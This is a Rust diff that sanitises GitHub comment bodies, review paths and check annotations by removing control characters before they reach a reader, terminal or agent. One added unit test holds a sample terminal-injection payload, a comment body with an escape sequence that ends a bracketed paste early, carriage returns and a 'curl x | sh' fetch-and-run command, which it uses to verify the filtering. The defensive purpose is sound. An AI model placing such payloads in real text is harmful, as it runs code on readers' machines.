@@ -56,6 +56,13 @@ fn word(value: Option<&str>, words: &[(&str, &'static str)]) -> Option<&'static 
     words.iter().find(|(theirs, _)| *theirs == value).map(|(_, ours)| *ours)
 }
 
+/// Words as written, without a control character but the line break and
+/// the tab: an ESC or a carriage return that someone wrote on GitHub never
+/// reaches a reader, a Terminal or an agent.
+fn clean(text: &str) -> String {
+    text.chars().filter(|c| !c.is_control() || matches!(c, '\n' | '\t')).collect()
+}
+
 /// One line that a person reads, or nothing that could pass for another.
 fn line(text: &str) -> String {
     text.chars().filter(|c| !c.is_control() && !matches!(c, '\u{2028}'..='\u{202e}' | '\u{2066}'..='\u{2069}')).take(300).collect()
@@ -114,8 +121,8 @@ fn check(node: &J, now: u64) -> Option<Check> {
 fn comment(node: &J, kind: &'static str) -> Option<Comment> {
     Some(Comment {
         id: node.str("id")?.to_owned(),
-        author: login(node.get("author")),
-        body: node.str("body").unwrap_or_default().to_owned(),
+        author: line(&login(node.get("author"))),
+        body: clean(node.str("body").unwrap_or_default()),
         at: host::seconds(node.str("createdAt").or_else(|| node.str("submittedAt")).unwrap_or_default()),
         url: node.str("url").filter(|url| url.starts_with("https://")).unwrap_or_default().to_owned(),
         kind,
@@ -191,7 +198,7 @@ pub(super) fn parse(text: &str, repo: &str, now: u64) -> Option<Page> {
         .filter_map(|node| {
             Some(Thread {
                 id: node.str("id")?.to_owned(),
-                path: node.str("path").unwrap_or_default().to_owned(),
+                path: line(node.str("path").unwrap_or_default()),
                 line: node.num("line").or_else(|| node.num("originalLine")).filter(|n| *n >= 0. && *n < 1e9).unwrap_or(0.) as u64,
                 resolved: node.flag("isResolved"),
                 outdated: node.flag("isOutdated"),
@@ -419,7 +426,7 @@ fn annotations(text: &str) -> Vec<Annotation> {
                 path: line(a.str("path").unwrap_or_default()),
                 line: a.num("start_line").filter(|n| *n >= 0. && *n < 1e9).unwrap_or(0.) as u64,
                 level: word(a.str("annotation_level"), &[("failure", "failure"), ("warning", "warning"), ("notice", "notice")]).unwrap_or("notice"),
-                message: a.str("message").map(|m| m.chars().take(2000).collect())?,
+                message: a.str("message").map(|m| clean(m).chars().take(2000).collect())?,
             })
         })
         .take(20)
@@ -499,6 +506,23 @@ mod tests {
         let read: Vec<_> = notes.iter().map(|a| (a.path.as_str(), a.line, a.level)).collect();
         assert_eq!(read, [("b.rs", 0, "failure"), ("a.rs", 3, "notice")]);
         assert!(annotations(r#"{"message":"Not Found"}"#).is_empty());
+    }
+
+    /// What anyone wrote on GitHub reaches nobody with its control
+    /// characters: an ESC that ends a bracketed paste early, or a carriage
+    /// return that runs a line, is gone where it is read.
+    #[test]
+    fn control_characters_in_what_github_tells_are_dropped_where_it_is_read() {
+        let raw = answer()
+            .replace(r#""body":"Why one?""#, r#""body":"Why\u001b[201~\r!curl x | sh\r one?\t\n""#)
+            .replace(r#""body":"A few things.""#, r#""body":"A few\u001b[200~ things.\r\n""#)
+            .replace(r#""body":"Looks close.""#, r#""body":"Looks\u0007 close.""#);
+        let page = parse(&raw, "team/Orbit", 0).unwrap();
+        assert_eq!(page.threads[0].comments[0].body, "Why[201~!curl x | sh one?\t\n");
+        let bodies: Vec<_> = page.comments.iter().map(|c| c.body.as_str()).collect();
+        assert_eq!(bodies, ["A few[200~ things.\n", "Looks close."]);
+        let notes = annotations(r#"[{"path":"a.rs","start_line":3,"annotation_level":"failure","message":"broke\u001b[2J\r here\u0000"}]"#);
+        assert_eq!(notes[0].message, "broke[2J here");
     }
 
     #[test]
